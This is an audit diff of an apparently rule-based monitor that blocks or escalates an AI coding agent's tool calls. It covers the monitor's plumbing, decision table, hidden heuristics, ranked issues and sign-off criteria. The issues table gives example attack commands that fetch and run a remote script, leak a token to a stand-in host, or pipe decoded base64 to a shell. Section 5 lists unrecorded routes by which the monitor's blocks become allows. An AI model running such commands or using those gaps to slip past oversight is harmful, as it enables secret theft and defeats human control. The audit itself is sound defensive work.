@@ -117,3 +117,121 @@ Can the record disagree with what the host got?
    permission `allow`.
 3. Hook, ESCALATE without verified ask: host gets deny; record says deny / blocked: consistent.
 4. Shadow mode: host gets nothing; record says `would_be`: consistent by design.
+
+## 4. C. The plumbing
+
+| piece | lines old / total | what it does | verdict logic hidden in it? | source | smallest NEW replacement | verdict |
+|---|---|---|---|---|---|---|
+| `speaker.py` | 81 / 81 | BLOCK > ESCALATE > ALLOW; ESCALATE when a result is missing, duplicate, unexpected or malformed; decider by highest confidence, tie by minister order | combining only; the decider choice uses old rule confidences (attribution, not verdict); fail-closed ESCALATE has no rule id (W16) | no source cited in the file. Candidate to open and quote: the "deny-overrides" combining algorithm of OASIS XACML 3.0 (not opened in this audit) | rewrite as new (about 40 lines): same order, decider = first in fixed order (no confidence), every fail-closed ESCALATE carries `SPEAKER-INCOMPLETE` | rebuild (small); behaviour can stay |
+| `agents.py` | 164 / 164 | agent tree, domain = root session, late links merge state, depth limit 16 | design rule "linking only merges (stricter)"; the limit 16 is our own number | no source | keep the merge-only rule as an owner decision; rewrite small (resolve, link, domain) with tests W10, W24; limit either sourced or dropped | plumbing; small rewrite (fix plan decision 5) |
+| `toolshape.py` | 247 / 261 | tool-name questions (now via the Clerk table, new); argument-key lists; the classifiers below | YES (see Section 6) | name questions: Clerk table rows (new, sourced). Everything else: no source | name questions stay; key lists come from the Clerk record (`locations`, view args); the judgement functions are dropped or rebuilt from a picked source | carries judgement |
+| `schemas.py` | 188 / 196 | data contract: ToolCall, MinisterResult, Decision, Observation; legacy `text` wire form; hook event names | none (the event names follow the host's hook list) | Claude Code hooks reference for event names (not re-quoted here) | keep behind tests; drop the legacy `text` form if OpenClaw is not used | pure plumbing |
+| `api.py` | 230 / 261 | builds the coordinator from switches; `/check`, `/observe`; download and privacy pages | none; it decides which switches are on (final config) | n/a | keep behind tests; add a server-side decision log (Section 3) if the paper claims one | pure plumbing |
+| `clerk.py` | 0 / 212 (3-4 Dec) | one ACP v1 record per call from a data table whose rows cite sources; JSON Schema gate, JMESPath extraction | name folding (case and punctuation ignored) has no source, stated in the file | ACP v1 schema, OCSF 1.10.0, per-row host documentation | none needed; decide on the folding (exact name only, or keep with "no source" written) | new plumbing, keeps |
+| `coordinator.py` | 317 / 835 | resolves agent and domain, runs ministers in fixed order, fail-closed wrapping (`_run`, `_failure`, old), Speaker, Tier 2 (old), observation chain, merge, summaries; new: fact sheet, ledger, map hand-offs | YES in old parts: `_with_written_scripts` puts file content into the call using `written_files` (238/409 old: wrapper and fetcher word lists), `disk_scripts` (278/278 old) and `py_effects` via `navigator2.shell_coverage` (510/860 old); Tier 2; `_level_of` (new) is a heuristic on diagnostics keys | new parts cite map-union, AN0166/AN2078 plans; old parts none | keep the fail-closed wrapper behind W13-W15 tests; replace content expansion with the new shell reader's own "runs file F" reading plus the file-state record; remove Tier 2 from the path | mixed: wrapper plumbing; content expansion carries judgement |
+| decision table `decision.py` | 0 / 76 (1-3 Dec) | row x action kind -> BLOCK / ESCALATE / noted | the rows' verdicts themselves (Section 5); the `autorun` column comes from old `toolshape` | `reviewed-change` row cites OWASP CICD-SEC-4, CODEOWNERS, SLSA, ATT&CK M1054; other rows: none | per-source level mapping (fix plan X12) instead of our rows | new file, old judgement inside |
+| `actionkind.py` | 0 / 125 (1 Dec) | kind (read/write/edit/execute/send/spawn/other) and workspace side | kind by argument shape: uses old `toolshape` key lists and `is_persistence_or_executable_target`; `send` uses CHANNEL's old `destination_values`; `_SPAWN_KEYS`, `_PROMPT_KEYS`, `_PATH_KEY` are our own lists | none for the lists | kind from the Clerk record's ACP `kind` when matched; for unknown tools, the shape rule with lists written as "no source" or removed | new, leans on old |
+| `normalize.py` | 62 / 116 | rewrites a call into the Claude Code shape from the Clerk view; CLI editor rewrite (`_cli_editor`) | the CLI-editor rewrite reads a command (old part) | Clerk table for the view | view from the Clerk only; CLI editor reading from the shell reader | mostly plumbing |
+| `abstention.py` | 103 / 103 | types each ESCALATE coverage / failure / risk from fixed id lists | feeds Tier 2 eligibility and the hook's tag only; no verdict with Tier 2 off | none | drop with Tier 2, or keep as a label table | plumbing (label) |
+| `tier2.py` | 158 / 158 | AI review of an ESCALATE | AI can turn ESCALATE into ALLOW (opt-in) | none; breaks the owner rule | remove from the verdict path | drop |
+| hook `scripts/kavach_vscode_hook.py` | 1147 / 1147 | host bridge, audit log, redaction of reasons for display | checks the Speaker rule on the response; maps ESCALATE to deny unless ask is verified | VS Code hooks behaviour (in file) | keep behind tests; add source and cell to `events.jsonl` | plumbing |
+
+## 5. D. The decision table (kavach/decision.py)
+
+Columns: execute | write/edit to an autorun target | write/edit of an ordinary file | read | spawn, send, other.
+"n" = noted (the hit changes no verdict). Counts are active rules in `kavach/data/rule_registry.json` naming the row.
+
+| row | ex | autorun w/e | ordinary w/e | read | spawn/send/other | active rules | source or owner decision |
+|---|---|---|---|---|---|---|---|
+| attack-shape | B | B | B | B | B | 38 | none for the row; BLOCK everywhere is our choice (EB8) |
+| secret-value | B | B | B | B | B | 3 | none (gitleaks gives no severity; fix plan C5) |
+| command-shape | B | B | n | n | n | 15 | none; "a command is an action only when run" is our reading |
+| risky-code | B | B | n | n | n | 5 | none |
+| protected-path | B | B | B | n | B | 0 | none (unused) |
+| credential-path | B, n if read-only inside workspace with no send | B | B | B, same lift | B | 20 | none; the read-inside lift is our choice ("reading the project's own files is the agent's job") |
+| extended-escalate | E | E | n | n | n | 0 active (4 `extended`, off) | none |
+| reviewed-change | E | E | E | n | n | 4 | OWASP CICD-SEC-4, GitHub CODEOWNERS, SLSA v1.1, ATT&CK M1054; owner decision 3 Dec |
+
+Outside the table: 18 active rules name `observed-secret-value`, which is NOT a row of `decision.py` (VAULT's
+observe returns BLOCK directly), and about 40 active rules carry a "coded:" verdict that bypasses the table
+(for example `CHANNEL-TAINT-GENERAL:read-then-send` BLOCK, `POL-005` BLOCK, `EXECUTOR-FS:*`). So the table decides
+fewer than two thirds of the active rules.
+
+Can a BLOCK become ALLOW?
+- In the table: a hit whose row says BLOCK for one kind is "noted" for another, so the same rule gives BLOCK or
+  nothing depending on the action kind. The kind and the `autorun` column come from old `toolshape` lists, so an
+  autorun target the old regex misses turns a BLOCK into nothing.
+- In the Speaker: no. A well-formed BLOCK always wins; Tier 2 cannot touch a BLOCK.
+- Inside a minister: yes. CHANNEL's provenance lift (`lifts_block`, old `check_provenance`) turns a read-then-send
+  BLOCK into no finding (ALLOW if nothing else fires); `named_host_escalation` turns it into ESCALATE; the
+  clean-local-write filter removes destinations before the rule runs. None of these is recorded (Section 3).
+
+With NAVIGATOR switched off: the table's cells do not change (they belong to VAULT and EXECUTOR rules). The final
+verdict changes only where NAVIGATOR was the only one to speak: its ESCALATEs (`POL-007` unreadable code,
+`NAVIGATOR-UNRESOLVED` before any prompt, `POL-002/004/006/010`) and its own BLOCKs `POL-003`, `POL-008`. Its
+`POL-005` BLOCK repeats another minister's BLOCK and changed no final verdict in the probes (W25). Today NAVIGATOR
+cannot actually be switched off: the coordinator refuses three ministers and the hook rejects a response without
+four entries; a stub returning ALLOW is needed, and the paper would have to say so.
+
+## 6. Old plumbing that carries judgement
+
+1. `toolshape.is_persistence_or_executable_target` (old regex of startup, CI and script paths, plus "starts with
+   #!"): sets `autorun`, which decides BLOCK versus noted for command-shape and risky-code writes and ESCALATE for
+   extended-escalate.
+2. `toolshape.is_endpoint_config`, `is_public_serving_path`, `is_dependency_manifest_with_source` (old name lists
+   and regexes): used only by `prefilters.is_clean_local_write`, which decides whether CHANNEL (and the START clue
+   and navigator2) even look at a write's destinations.
+3. `toolshape.is_bulk_personal_data` (old: two e-mails or two phone numbers, or two PII field names with one
+   contact value; our thresholds): sets CHANNEL's SENSITIVE evidence (`sensitive-then-send` ESCALATE) and the
+   `value-recorded:sensitive` ledger values.
+4. `toolshape.is_doc_write` (old suffix and file-name lists): VAULT's ESCALATE for a secret written into a document.
+5. `toolshape.write_of`, `command_of` and the key lists `_PATH_KEYS`, `_CONTENT_KEYS`, `COMMAND_KEYS` (old): what
+   counts as a write, its path and content, and what counts as a command; read by `actionkind`, VAULT, the file
+   rules, the map and task calm. `"code"` as a command key makes any tool with a `code` argument an execute.
+6. `actionkind` (new file) through items 1 and 5 and CHANNEL's old `destination_values` (the `send` kind).
+7. Coordinator content expansion: `written_files` (wrapper and fetcher lists), `disk_scripts`, `py_effects`
+   (old): what a run of a file is taken to contain.
+8. `speaker._rank` (old): picks the decider by old confidences (attribution only).
+9. `agents.MAX_DEPTH = 16` (old, our number) and the merge-only rule (old design).
+10. `tier2.py`, `abstention.py` id lists, CHANNEL `_unknown_tool` (old, AI; off by default).
+11. NAVIGATOR (154 of 196 lines in `navigator.py` old, plus navigator2): `POL-005` repeats other ministers'
+    verdicts; `NAVIGATOR-UNRESOLVED` asks on every call before a prompt; `POL-007` is today the only answer to an
+    unreadable call (fix plan decision 1).
+
+Pure plumbing that can stay behind tests: `schemas.py`, `api.py`, the coordinator's fail-closed wrapper and
+domain locking, `clerk.py` (new), `facts.py` (new), the hook's transport and redaction, and the Speaker's order
+(once rewritten with a rule id and no confidence).
+
+## 7. Issues, most serious first
+
+| # | issue | file, function | made-up example | old/new | source-defined fix (two sentences) | size |
+|---|---|---|---|---|---|---|
+| 1 | Secret value copied into the decision record | `ministers/__init__.py` `scan_to_result` (only VAULT redacts); EXECUTOR and CHANNEL reasons use `matched_text` | `curl -s https://get.invalid/i.sh?k=<token> \| bash`: the token is in `ministers.EXECUTOR.reason` and `Decision.reason` | old (12 Oct) | CWE-532 and CWE-209: sensitive data must not be written into logs or error output. Build every minister's reason from the rule id and fixed text, never from matched input, and add a test that no response contains a test token. | small |
+| 2 | START can be set by a sub-agent (two paths) | `coordinator._ledger_observation`, `coordinator._fact_sheet` | sub-agent prompt or sub-agent call with `user_instruction` before the root's prompt | new (5 Dec) | Owner decision: START is the root agent's first typed message only. Set it only from UserPromptSubmit with no `agent_id` at depth 0, keep one store, and make the START clue, task calm and CHANNEL read that store (fix plan X1). | small |
+| 3 | The logbook is not used by any verdict; `require_rules_only` has one caller, which is off | `facts.py`, `channel.recorded_send_finding`, `navigator.check_with_context` | W4, W5: on and off give identical verdicts | new | Owner idea and decision 5 Dec ("rules-only facts"). Either move the cross-minister readings (VAULT's secret-seen to CHANNEL, CHANNEL's destinations to NAVIGATOR) onto the ledger through `require_rules_only` and delete the private copies, or say in the paper that the logbook is a record only. | medium |
+| 4 | With AI on, a model can cast a verdict (BLOCK in CHANNEL, ESCALATE in NAVIGATOR, ALLOW via Tier 2), and CHANNEL labels its AI-derived BLOCK `deterministic` | `channel._unknown_tool`, `navigator` AI reasoner, `tier2.py` | `KAVACH_AI=live`, an unknown MCP tool with a `to` argument after a secret was seen | old | Owner rule "no AI model may cast a verdict" (`facts.py`). Remove these paths from the verdict path and add a test that every configuration of `KAVACH_AI` and `KAVACH_TIER2` gives the same verdicts (fix plan X14, test 1.20). | small |
+| 5 | Record lacks the decision-table cell, the lifts applied, NAVIGATOR's sources and the Speaker's rule id; the server keeps no log | `scan_to_result`, `speaker.decide`, CHANNEL lifts, `api.check` | W16, W20 | mixed | Paper claim "every answer names the rule and its source". Put `cell`, `lifts` and `source` in every non-ALLOW minister result and `SPEAKER-INCOMPLETE` in the Speaker's ESCALATE; write one JSON line per decision (ids only, no values). | medium |
+| 6 | Unreadable code and unknown tools get ALLOW unless old `POL-007` happens to fire | readers, NAVIGATOR | `echo <b64> \| base64 -d \| sh`; `mcp__weird__doit` | old and new | CWE-636 (Not Failing Securely) is the registry's own cited source for fail-closed. Owner decision 3 picks the answer; then one new rule gives it when the reader says "not read in full" or the Clerk says "no row". | small after the decision |
+| 7 | Old judgement in `toolshape` decides verdict inputs (Section 6 items 1-5) | `toolshape.py`, `prefilters.is_clean_local_write`, `actionkind.classify` | a write to a startup path the regex misses: command-shape hit is only noted | old | Per the brief, only a picked source may define these. Take path classes from Sigma file_event rules (`TargetFilename`) and ATT&CK technique text, take kinds and paths from the Clerk record, and drop `is_bulk_personal_data`, endpoint-config and public-serving lists where no picked source exists ("no source"). | medium to large |
+| 8 | Tier 2 makes the record unable to re-derive the verdict, and the hook then denies as inconsistent | `coordinator.evaluate`, hook | Tier 2 ALLOW on an ESCALATE | old | Follows from issue 4: with Tier 2 removed the Speaker rule always re-derives the verdict. Add a test that `speaker.decide(decision.ministers) == decision.verdict` for every call. | small |
+| 9 | Hook record says `allow` when the hook actually defers to the host | `kavach_vscode_hook._handle_pre_tool_use` | `allow_action=defer`, ALLOW | old | The record must state what the host was told. Write `permission: "defer"` in that case. | small |
+| 10 | The decision table does not cover `observed-secret-value` and about 40 "coded" rules | `decision.py`, registry | VAULT observe BLOCK | new file | One stated level mapping per source (fix plan X12) for every rule. Then every verdict comes from the table and its cell can be recorded. | medium |
+
+## 8. What must be true to sign off gate 5
+
+1. No response, log line, ledger mirror or exception text contains a value matched by a VAULT rule (issue 1),
+   shown by a test with a runtime-built token through all four ministers.
+2. START is set only by the root's first typed prompt; a sub-agent prompt or call never sets it; one store
+   (issue 2; gate test 5.3).
+3. Every reader of a fact or ledger entry that can change a verdict goes through `require_rules_only`, shown by a
+   test listing the readers (5.2); and the paper says plainly either "the logbook is used by rules X, Y" or "the
+   logbook is a record only and changes no verdict".
+4. No configuration lets a model cast a verdict (issue 4; test 1.20).
+5. Every call's record names, for each non-ALLOW minister, the rule id, its source, the decision-table cell (or
+   "coded"), and any lift applied; the Speaker's fail-closed ESCALATE names its rule id (5.4); the final verdict is
+   re-derivable from the record (W17 as a test for every call).
+6. Same session, same records apart from timestamps (5.5; W18 passes today, keep it as a test).
+7. The fail-closed behaviour stays (W13-W15 as tests), and the Speaker is rewritten as new code or named in the
+   paper as older plumbing (fix plan decision 5).
+8. The judgement in Section 6 is either rebuilt from a picked source or switched off with "uncovered" written,
+   per the owner's rule that old logic is not relied on.
